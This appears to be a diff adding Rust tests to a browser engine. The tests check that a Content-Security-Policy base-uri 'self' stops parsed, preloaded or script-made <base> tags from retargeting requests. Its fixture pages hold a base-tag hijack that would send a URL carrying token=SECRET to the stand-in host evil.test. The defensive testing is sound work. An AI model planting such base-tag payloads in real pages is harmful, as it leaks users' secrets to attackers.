@@ -169,11 +169,17 @@ struct Manual {
 
 impl Manual {
     fn start(html: &str, files: &[(&str, &str)]) -> Manual {
+        Manual::start_with_csp(html, files, None)
+    }
+
+    /// [`Manual::start`] for a document answered with the `Content-Security-Policy` header `csp`.
+    fn start_with_csp(html: &str, files: &[(&str, &str)], csp: Option<&str>) -> Manual {
         let mut thread = crate::browser_thread().unwrap();
         let rec = Rc::new(Recorder::default());
         thread.browser.set_observer(Some(rec.clone()));
         thread.browser.set_engine_hooks(Some(rec.clone()));
         let loader = Rc::new(ManualLoader::default());
+        *loader.document_csp.borrow_mut() = csp.map(str::to_owned);
         loader.files.borrow_mut().insert(format!("{ORIGIN}/"), html.to_owned());
         for (path, body) in files {
             loader.files.borrow_mut().insert(format!("{ORIGIN}{path}"), (*body).to_owned());
@@ -358,6 +364,97 @@ fn base_href_in_scanned_markup_resolves_later_urls() {
     m.wait_load();
     assert_eq!(m.console(), ["a", "b", "inline"]);
     assert_eq!(m.loader.requests.borrow().len(), 3, "{:?}", m.loader.requests.borrow());
+}
+
+const SCANNED_BASE_PAGE: &str = r#"<!doctype html><body><script src="/a.js"></script><base href="http://evil.test/x/">
+        <img src="px.png?token=SECRET"><script src="b.js"></script><script>console.log('inline')</script></body>"#;
+
+/// Without a policy a scanned `<base>` the parser has not reached yet sends the scanned URLs to its host.
+#[test]
+fn a_scanned_base_without_a_policy_retargets_the_speculative_requests() {
+    let mut m = Manual::start(SCANNED_BASE_PAGE, &[("/a.js", "console.log('a')")]);
+    m.wait_pending(&["/a.js"]);
+    m.thread.run_until_idle(Some(Instant::now() + Duration::from_millis(200)));
+    let requests = m.loader.requests.borrow().clone();
+    assert!(requests.iter().any(|u| u == "http://evil.test/x/b.js"), "{requests:?}");
+}
+
+/// Security review F1: under `base-uri 'self'` the parser ignores that `<base>`, and so must the
+/// preload scanner: no speculative request (credentialed, with the page's referrer and the
+/// relative URL's secret) goes to its host, and the later URLs resolve against the document.
+#[test]
+fn a_scanned_base_that_base_uri_refuses_does_not_retarget_the_speculative_requests() {
+    let mut m = Manual::start_with_csp(
+        SCANNED_BASE_PAGE,
+        &[("/a.js", "console.log('a')"), ("/b.js", "console.log('b')"), ("/px.png", "")],
+        Some("base-uri 'self'"),
+    );
+    m.wait_pending(&["/a.js"]);
+    m.thread.run_until_idle(Some(Instant::now() + Duration::from_millis(200)));
+    assert!(
+        m.loader.requests.borrow().iter().all(|u| !u.contains("evil.test")),
+        "requested {:?}",
+        m.loader.requests.borrow()
+    );
+    m.complete("/a.js");
+    m.settle();
+    m.wait_load();
+    assert_eq!(m.console(), ["a", "b", "inline"]);
+    assert!(m.loader.requests.borrow().iter().all(|u| !u.contains("evil.test")), "{:?}", m.loader.requests.borrow());
+}
+
+/// Security review F4 (its `__r10_rvcsp_dyn` page): under `base-uri 'self'` a `<base>` a script
+/// makes or edits never changes what relative URLs resolve to in the same call chain, and an allowed
+/// edit does.
+#[test]
+fn a_script_made_base_that_base_uri_refuses_is_ignored_at_once() {
+    let mut m = Manual::start_with_csp(
+        r#"<!doctype html><head></head><body><script>
+        const EVIL = 'http://evil.test/evil/', OK = '/ok/', out = {};
+        const probe = () => { const a = document.createElement('a'); a.setAttribute('href', 'p'); return a.href; };
+        const clear = () => document.querySelectorAll('base').forEach(b => b.remove());
+        out.start = probe();
+        const b = document.createElement('base'); b.href = EVIL; document.head.append(b);
+        out.a = probe(); out.a_baseURI = document.baseURI;
+        b.setAttribute('href', OK); out.b_ok = probe();
+        b.setAttribute('href', EVIL); out.c_evil = probe();
+        b.href = OK; out.c2_ok = probe(); b.href = EVIL; out.c2_evil = probe();
+        clear();
+        const e = document.createElement('base'); e.href = EVIL;
+        const g = document.createElement('base'); g.href = OK;
+        document.head.append(e, g); out.d_evil_first = probe();
+        clear();
+        document.head.append(g.cloneNode(true)); document.head.prepend(e.cloneNode(true)); out.d2_prepend = probe();
+        clear();
+        document.head.insertAdjacentHTML('beforeend', '<base href="' + EVIL + '">'); out.e_html = probe();
+        clear();
+        const d = document.createElement('div'); d.innerHTML = '<base href="' + EVIL + '">'; document.head.append(d); out.f_nested = probe();
+        clear();
+        const b2 = document.createElement('base'); b2.setAttribute('href', EVIL); document.head.append(b2);
+        const sc = document.createElement('script'); sc.setAttribute('src', 'x.js'); out.h_script = sc.src;
+        const im = document.createElement('img'); im.setAttribute('src', 'i.png'); out.h_img = im.src;
+        out.h_new_url = new URL('q', document.baseURI).href;
+        console.log(JSON.stringify(out));
+        </script></body>"#,
+        &[],
+        Some("base-uri 'self'"),
+    );
+    m.wait_load();
+    let console = m.console();
+    assert_eq!(console.len(), 1, "{console:?}");
+    let out: serde_json::Value = serde_json::from_str(&console[0]).unwrap();
+    for (key, got) in out.as_object().unwrap() {
+        let got = got.as_str().unwrap();
+        let expected = match key.as_str() {
+            "b_ok" | "c2_ok" => "http://site.test/ok/p",
+            "a_baseURI" => "http://site.test/",
+            "h_script" => "http://site.test/x.js",
+            "h_img" => "http://site.test/i.png",
+            "h_new_url" => "http://site.test/q",
+            _ => "http://site.test/p",
+        };
+        assert_eq!(got, expected, "{key}: {out}");
+    }
 }
 
 /// Nonce, `crossorigin`, `type=module`, `async` and `defer` scripts after
